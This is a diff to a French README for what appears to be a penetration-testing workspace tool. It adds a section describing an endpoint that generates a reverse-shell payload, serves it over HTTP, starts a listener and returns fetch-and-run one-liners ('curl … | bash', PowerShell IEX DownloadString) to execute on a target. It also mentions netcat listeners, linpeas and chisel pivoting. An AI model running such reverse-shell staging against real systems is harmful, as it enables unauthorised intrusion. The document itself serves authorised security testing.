@@ -492,6 +492,13 @@ Quand un shell tourne, des boutons sous la console envoient les commandes classi
 
 <p align="center"><img src="docs/img/console-listener.png" width="820" alt="Listener netcat : shell reçu de la cible, id et sudo -l tapés dans la console, boutons PTY, linpeas, conteneur…"><br><sub><i>Listener netcat : shell reçu de la cible, id et sudo -l tapés dans la console, boutons PTY, linpeas, conteneur…</i></sub></p>
 
+#### Reverse shell en une commande
+
+`POST /api/workspaces/<cible>/revshell` (LHOST détecté par défaut, LPORT au choix) monte toute
+la chaîne d'un coup : il **génère** le payload (`rev.sh` ou `rev.ps1`), le **sert** sur un port
+HTTP libre, lance le **listener**, et renvoie l'URL de staging et le one-liner à exécuter sur la
+cible (`curl … | bash`, ou `IEX(New-Object Net.WebClient).DownloadString(…)` sous Windows).
+
 ### Pivot
 
 - **chisel** (serveur, `--reverse`) : l'aide donne la commande client pour un proxy SOCKS5 ou un
